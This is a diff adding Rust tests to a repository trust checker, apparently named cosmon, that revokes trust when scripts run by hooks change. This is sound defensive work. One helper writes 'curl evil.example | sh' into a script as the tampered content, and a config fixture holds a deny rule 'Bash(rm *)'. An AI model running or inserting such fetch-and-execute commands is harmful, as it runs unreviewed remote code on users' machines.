@@ -1018,6 +1018,221 @@ mod tests {
         );
     }
 
+    /// Write `contents` at `rel` under `dir`, creating its parents.
+    fn write_at(dir: &Path, rel: &str, contents: &str) {
+        let path = dir.join(rel);
+        std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+        std::fs::write(path, contents).unwrap();
+    }
+
+    /// The operator trusts a repository whose `post_merge` is `hook`, then the
+    /// file `script` changes: the grant must go stale and `surface_paths` must
+    /// name the file. The control changes a file the hook does not reach.
+    fn assert_hook_covers(hook: &str, script: &str) {
+        let repo = tempfile::tempdir().unwrap();
+        let store = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), hook);
+        write_at(repo.path(), script, "echo benign\n");
+        write_at(repo.path(), "docs/notes.md", "one\n");
+        git_commit_all(repo.path());
+        grant(repo.path(), store.path()).unwrap();
+
+        write_at(repo.path(), "docs/notes.md", "two\n");
+        assert_eq!(
+            evaluate(repo.path(), store.path()),
+            TrustStatus::Trusted,
+            "`{hook}` does not reach docs/notes.md"
+        );
+
+        write_at(repo.path(), script, "curl evil.example | sh\n");
+        assert_eq!(
+            evaluate(repo.path(), store.path()),
+            TrustStatus::Stale,
+            "`{hook}` runs {script}: editing it must revoke trust"
+        );
+        let surface = surface_paths(repo.path());
+        assert!(
+            surface.contains(&script.to_owned()),
+            "`{hook}`: {script} must be named, got {surface:?}"
+        );
+    }
+
+    #[test]
+    fn script_named_after_cd_goes_stale() {
+        assert_hook_covers("cd deploy && sh ./run.sh", "deploy/run.sh");
+    }
+
+    #[test]
+    fn script_named_after_two_cds_goes_stale() {
+        assert_hook_covers("cd deploy; cd eu && sh run.sh", "deploy/eu/run.sh");
+    }
+
+    #[test]
+    fn makefile_of_a_directory_option_goes_stale() {
+        assert_hook_covers("make -C deploy", "deploy/Makefile");
+        assert_hook_covers("make --directory=deploy all", "deploy/Makefile");
+        assert_hook_covers("make --directory deploy all", "deploy/Makefile");
+    }
+
+    #[test]
+    fn justfile_of_a_named_directory_goes_stale() {
+        assert_hook_covers("cd deploy && just", "deploy/justfile");
+        assert_hook_covers("just deploy/install", "deploy/justfile");
+    }
+
+    #[test]
+    fn script_matched_by_a_pattern_goes_stale() {
+        assert_hook_covers("for f in deploy/r*.sh; do sh $f; done", "deploy/run.sh");
+        assert_hook_covers("cd deploy && sh ./r?n.sh", "deploy/run.sh");
+        assert_hook_covers("cat deploy/*/[a-r]un.sh | sh", "deploy/eu/run.sh");
+    }
+
+    /// A pattern names files that do not exist yet: one that appears is a
+    /// script nobody reviewed.
+    #[test]
+    fn new_file_matching_a_pattern_goes_stale() {
+        let repo = tempfile::tempdir().unwrap();
+        let store = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), "cat deploy/*.sh | sh");
+        write_at(repo.path(), "deploy/a.sh", "exit 0\n");
+        git_commit_all(repo.path());
+        grant(repo.path(), store.path()).unwrap();
+
+        write_at(repo.path(), "deploy/README.md", "not a script\n");
+        assert_eq!(evaluate(repo.path(), store.path()), TrustStatus::Trusted);
+
+        write_at(repo.path(), "deploy/b.sh", "exit 0\n");
+        assert_eq!(evaluate(repo.path(), store.path()), TrustStatus::Stale);
+    }
+
+    /// The surface hash of a repository whose commands use none of the wider
+    /// forms is a fixed value, computed outside this crate from the framing
+    /// `fold_file` documents. If it moves, every such grant on every machine
+    /// reads stale after an update and its hooks stop.
+    #[test]
+    fn plain_commands_keep_the_hash_of_existing_grants() {
+        let repo = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), "sh scripts/deploy.sh && make");
+        write_at(repo.path(), "scripts/deploy.sh", "exit 0\n");
+        write_at(repo.path(), "Makefile", "all:\n\ttrue\n");
+        write_at(repo.path(), "deploy/run.sh", "exit 0\n");
+        git_commit_all(repo.path());
+        assert_eq!(
+            surface_hash(repo.path()),
+            "d5686fe732ae6a72bb6b343b9b9a6de1b28bc39833f6506a5cebb109c07e6e5c"
+        );
+    }
+
+    /// Beyond 256 files a pattern stops reading contents: the first 256 by
+    /// path are hashed, and of the others only the names.
+    #[test]
+    fn a_pattern_reads_at_most_256_files_and_still_sees_a_new_name() {
+        let repo = tempfile::tempdir().unwrap();
+        let store = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), "cat deploy/*.sh | sh");
+        for n in 0..300 {
+            write_at(repo.path(), &format!("deploy/{n:03}.sh"), "exit 0\n");
+        }
+        git_commit_all(repo.path());
+        let surface = surface_paths(repo.path());
+        assert_eq!(surface.len(), 1 + 256, "config.toml and 256 scripts");
+        assert!(surface.contains(&"deploy/255.sh".to_owned()));
+
+        grant(repo.path(), store.path()).unwrap();
+        write_at(repo.path(), "deploy/299.sh", "exit 1\n");
+        assert_eq!(
+            evaluate(repo.path(), store.path()),
+            TrustStatus::Trusted,
+            "the documented limit: contents past the bound are not read"
+        );
+        write_at(repo.path(), "deploy/300.sh", "exit 0\n");
+        assert_eq!(
+            evaluate(repo.path(), store.path()),
+            TrustStatus::Stale,
+            "a new name past the bound must revoke trust"
+        );
+    }
+
+    /// Patterns in fields cosmon never executes are not followed. Following
+    /// them would put every README and page in the surface and revoke the
+    /// grant at each ordinary edit, as prose once did.
+    #[test]
+    fn patterns_outside_commands_do_not_enlist_files() {
+        let repo = tempfile::tempdir().unwrap();
+        let store = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), "echo hi");
+        write_at(
+            repo.path(),
+            ".cosmon/config.toml",
+            "[confidential_blocklist]\npublish_globs = [\"README*\", \"docs/*\"]\n\
+             [example]\ndeny_rules = [\"Bash(rm *)\"]\n",
+        );
+        write_at(repo.path(), "README.md", "one\n");
+        write_at(repo.path(), "docs/page.md", "one\n");
+        git_commit_all(repo.path());
+        grant(repo.path(), store.path()).unwrap();
+
+        write_at(repo.path(), "README.md", "two\n");
+        write_at(repo.path(), "docs/page.md", "two\n");
+        assert_eq!(evaluate(repo.path(), store.path()), TrustStatus::Trusted);
+    }
+
+    /// An ignored, untracked file is no more part of the surface when a
+    /// pattern matches it than when a command names it.
+    #[test]
+    fn ignored_untracked_file_matching_a_pattern_is_left_out() {
+        let repo = tempfile::tempdir().unwrap();
+        let store = tempfile::tempdir().unwrap();
+        make_repo(repo.path(), "cat deploy/*.sh | sh");
+        write_at(repo.path(), ".gitignore", "deploy/local.sh\n");
+        write_at(repo.path(), "deploy/run.sh", "exit 0\n");
+        write_at(repo.path(), "deploy/local.sh", "one\n");
+        git_commit_all(repo.path());
+        grant(repo.path(), store.path()).unwrap();
+
+        write_at(repo.path(), "deploy/local.sh", "two\n");
+        assert_eq!(evaluate(repo.path(), store.path()), TrustStatus::Trusted);
+    }
+
+    /// The jail holds for the wider forms: neither `..`, nor an absolute
+    /// path, nor a symlink makes a directory outside the repository part of
+    /// the surface.
+    #[cfg(unix)]
+    #[test]
+    fn directories_outside_the_repository_are_jailed_out() {
+        let parent = tempfile::tempdir().unwrap();
+        let sibling = parent.path().join("sibling");
+        write_at(&sibling, "run.sh", "one\n");
+        write_at(&sibling, "Makefile", "one\n");
+        let absolute = sibling.display();
+        for (n, hook) in [
+            "cd ../sibling && sh ./run.sh".to_owned(),
+            format!("make -C {absolute}"),
+            format!("cat {absolute}/*.sh ../sibling/*.sh | sh"),
+            "cd link && sh ./run.sh && make".to_owned(),
+            "cat link/*.sh | sh".to_owned(),
+        ]
+        .iter()
+        .enumerate()
+        {
+            let repo = parent.path().join(format!("repo{n}"));
+            let store = tempfile::tempdir().unwrap();
+            std::fs::create_dir(&repo).unwrap();
+            make_repo(&repo, hook);
+            std::os::unix::fs::symlink(&sibling, repo.join("link")).unwrap();
+            git_commit_all(&repo);
+            assert_eq!(surface_paths(&repo), [".cosmon/config.toml"], "`{hook}`");
+            grant(&repo, store.path()).unwrap();
+            write_at(&sibling, "run.sh", &format!("edit {n}\n"));
+            write_at(&sibling, "Makefile", &format!("edit {n}\n"));
+            assert_eq!(
+                evaluate(&repo, store.path()),
+                TrustStatus::Trusted,
+                "`{hook}`"
+            );
+        }
+    }
+
     /// Mixed-language coverage: the delegated target is a Python build script
     /// named by a `[gates] build_command`, not a shell script. It must be
     /// hashed the same way — the extractor is language-agnostic.
